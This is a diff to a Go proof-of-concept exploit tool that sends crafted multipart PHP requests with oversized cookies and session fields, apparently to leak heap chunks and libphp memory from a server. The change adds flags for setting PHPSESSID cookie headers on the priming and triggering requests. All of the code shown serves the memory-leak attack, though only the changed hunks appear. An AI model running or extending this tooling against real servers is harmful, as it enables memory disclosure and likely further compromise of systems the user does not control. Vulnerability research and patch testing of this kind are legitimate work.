@@ -49,6 +49,8 @@ type config struct {
 	aval         int
 	afile        int
 	asid         string
+	sidhdr       string
+	asidhdr      string
 	baFirst      bool
 	acount   int
 	forgepos int
@@ -186,13 +188,13 @@ func kaPair(c config) (string, string, int, error) {
 		}
 		time.Sleep(150 * time.Millisecond)
 	}
-	aResp, err := sendReq(c, conn, rw, buildA(c), strings.Repeat("S", 17), "", true)
+	aResp, err := sendReq(c, conn, rw, buildA(c), strings.Repeat("S", 17), c.asidhdr, true)
 	if err != nil {
 		return "", "", 0, fmt.Errorf("A: %w", err)
 	}
 	for i := 1; i < c.acount; i++ {
 		time.Sleep(200 * time.Millisecond)
-		aResp, err = sendReq(c, conn, rw, buildA(c), strings.Repeat("S", 17), "", true)
+		aResp, err = sendReq(c, conn, rw, buildA(c), strings.Repeat("S", 17), c.asidhdr, true)
 		if err != nil {
 			return aResp, "", 0, fmt.Errorf("A%d: %w", i+1, err)
 		}
@@ -322,10 +324,10 @@ func makeQuery(c config) string {
 }
 
 func extraCookies(c config) string {
-	if c.ncookies <= 0 {
-		return ""
+	parts := make([]string, 0, c.ncookies+1)
+	if c.sidhdr != "" {
+		parts = append(parts, "PHPSESSID="+c.sidhdr)
 	}
-	parts := make([]string, 0, c.ncookies)
 	for i := 0; i < c.ncookies; i++ {
 		parts = append(parts, fmt.Sprintf("o%d=%s", i, strings.Repeat("B", c.cookielen)))
 	}
@@ -362,6 +364,8 @@ func main() {
 	flag.IntVar(&c.afile, "afile", 64, "A uploaded file part size")
 	flag.IntVar(&c.acount, "acount", 1, "A priming requests to send before B")
 	flag.StringVar(&c.asid, "asid", "\x00", "A's PHPSESSID field value (previous cookie length)")
+	flag.StringVar(&c.sidhdr, "sidhdr", "", "Cookie: PHPSESSID header value on B")
+	flag.StringVar(&c.asidhdr, "asidhdr", "", "Cookie: PHPSESSID header value on A")
 	flag.BoolVar(&c.baFirst, "ba", false, "send a B request before the A priming requests")
 	flag.IntVar(&c.stage, "stage", 1, "PoC stage shape to send: 1 chunk leak, 2 libphp leak")
 	flag.IntVar(&c.s2n, "s2n", 983, "stage 2 group count")
@@ -419,7 +423,7 @@ func main() {
 		aResp := ""
 		if c.acount > 0 {
 			var err error
-			aResp, err = post(c, buildA(c), strings.Repeat("S", 17), "")
+			aResp, err = post(c, buildA(c), strings.Repeat("S", 17), c.asidhdr)
 			if err != nil {
 				fmt.Printf("attempt %d: A: %v\n", attempt, err)
 			} else if c.dumpA != "" {
@@ -427,7 +431,7 @@ func main() {
 			}
 			for ai := 1; ai < c.acount; ai++ {
 				time.Sleep(200 * time.Millisecond)
-				if aResp, err = post(c, buildA(c), strings.Repeat("S", 17), ""); err != nil {
+				if aResp, err = post(c, buildA(c), strings.Repeat("S", 17), c.asidhdr); err != nil {
 					fmt.Printf("attempt %d: A%d: %v\n", attempt, ai+1, err)
 				} else if c.dumpA != "" {
 					_ = os.WriteFile(c.dumpA, []byte(aResp), 0o644)
